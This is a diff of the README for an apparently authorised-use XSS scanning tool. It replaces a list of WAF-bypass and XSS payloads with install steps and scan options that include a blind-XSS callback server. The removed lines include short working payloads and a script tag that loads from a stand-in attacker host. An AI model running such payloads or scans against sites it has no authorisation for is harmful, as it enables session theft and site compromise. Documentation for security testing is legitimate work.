@@ -14,91 +14,86 @@ A unified XSS testing framework that combines the features of:
 | **dalfox** (hahwul/dalfox) | Reflected/DOM/static analysis, context-based payload selection |
 | **PortSwigger XSS Cheat Sheet** | Context-categorized payloads (HTML, attribute, JS, CSS, URL, SVG, polyglot, bypass, OOB) |
 
-## WAF Bypass & XSS Payloads
+## 📦 One-Click Install
 
-Yes, the tool comes with WAF bypass and XSS payloads:
+On **Windows**, simply double-click:
 
-**WAF Bypass Payloads:**
-- Case variation: `<ScrIpt>alert(1)</ScrIpt>`
-- Escape obfuscation: `<script>ale\\rt(1)</script>`
-- Hex encoding: `<script>al\\x65rt(1)</script>`
-- Comma bypass: `<script>a,l,e,r,t,(,1,)</script>`
-- String concat eval: `<script>eval('al'+'ert(1)')</script>`
-- Bracket access: `<script>top['ale'+'rt'](1)</script>`
-- URL encoded script tag: `<%2573cript>alert(1)</%2573cript>`
-- External script src: `<script src=//attacker.com/xss.js>`
+```bash
+install.bat
+```
 
-**XSS Payload Categories:**
-- HTML: `<script>`, `<body onload>`, `<iframe>`, `<details open ontoggle>`, `<audio onerror>`
-- Attribute: `onmouseover`, `autofocus onfocus`, `onclick`, `onload`, `onerror`
-- JavaScript context: `'-alert(1)-'`, `");alert(1);//`, `${alert(1)}`
-- CSS: `@import`, `<link rel=stylesheet>`, `background:url('javascript:...')`
-- URL: `javascript:`, `data:text/html`, `vbscript:`
-- SVG: `<svg onload>`, `<animate onbegin>`, `<foreignObject>` XSS
-- Polyglots: multi-context working payloads
-- OOB / Blind XSS: callback-based beacons (xsshunter-express style)
+This will:
+1. Check if Python is installed
+2. Install all required packages from `requirements.txt`
 
-## Installation
-
+**Manual install:**
 ```bash
 cd "C:\Users\sunji\opencode\xss-combined-tool"
 python -m pip install -r requirements.txt
 ```
 
-Requires: `requests`, `beautifulsoup4`, `lxml`, `colorama`, `tqdm`, `python-dateutil`.
+Requires: `requests`, `beautifulsoup4`, `lxml`, `colorama`, `tqdm`, `python-dateutil`
 
-## Usage
+---
 
-**Simplest run (everything in one command):**
+## 🚀 Full Running Process
+
+### Option 1: Full Scan (Everything in One Command)
+Run parameter discovery + reflected/stored XSS + DOM XSS + out-of-band XSS together:
 
 ```bash
 python main.py -u "https://target.com/page?id=1" --all
 ```
 
-**Scan only reflected/stored XSS:**
-
+### Option 2: Reflected / Stored XSS Scan Only
 ```bash
 python main.py -u "https://target.com/page?id=1" --scan
 ```
 
-**With POST data:**
-
+### Option 3: Scan with POST Data
 ```bash
 python main.py -u "https://target.com/comment" --data "name=test&comment=hello" --scan
 ```
 
-**With cookies and proxy (Burp Suite):**
-
+### Option 4: With Cookies and Proxy (Burp Suite)
 ```bash
 python main.py -u "https://target.com/page" --cookie "session=abc123" \
   --header "X-Forwarded-For: 127.0.0.1" --proxy http://127.0.0.1:8080 --scan
 ```
 
-**Start out-of-band (XSS Hunter) callback server:**
+### Option 5: Start Out-of-Band (XSS Hunter) Callback Server
+Use this to catch blind XSS beacons:
 
 ```bash
 python main.py --oob-server --oob-port 8888
 ```
 
-## Output
+Beacons are logged to `xss_hunter_beacons.json`.
 
-Reports are written to the `reports/` folder:
+### Option 6: View Help
+```bash
+python main.py --help
+```
+
+---
+
+## 📄 Output Reports
+
+After scanning, reports are saved in the `reports/` folder:
 
 - `xss_report_<timestamp>.json` — full structured findings
 - `xss_report_<timestamp>.csv` — spreadsheet-friendly findings
 - `xss_report_<timestamp>.html` — human-readable report with severity colors
 
-Beacons from the callback server are logged to `xss_hunter_beacons.json`.
+---
 
-## Legal / ethical notice
+## ⚠️ Legal / Ethical Notice
 
 Use this tool **only on targets you own or have explicit written permission to test**. Unauthorized XSS scanning may violate laws and terms of service. The author is not responsible for any misuse.
 
-## Disclaimer
+---
 
-This is a security-testing helper for authorized assessments. Payloads are drawn from public research (PortSwigger XSS Cheat Sheet and related open source projects). Always validate findings manually before reporting.
-
-## Credits
+## 👨‍💻 Credits
 
 Developed by: **r00t_d3f4ult**  
 GitHub: https://github.com/Sunjid-Ahmed
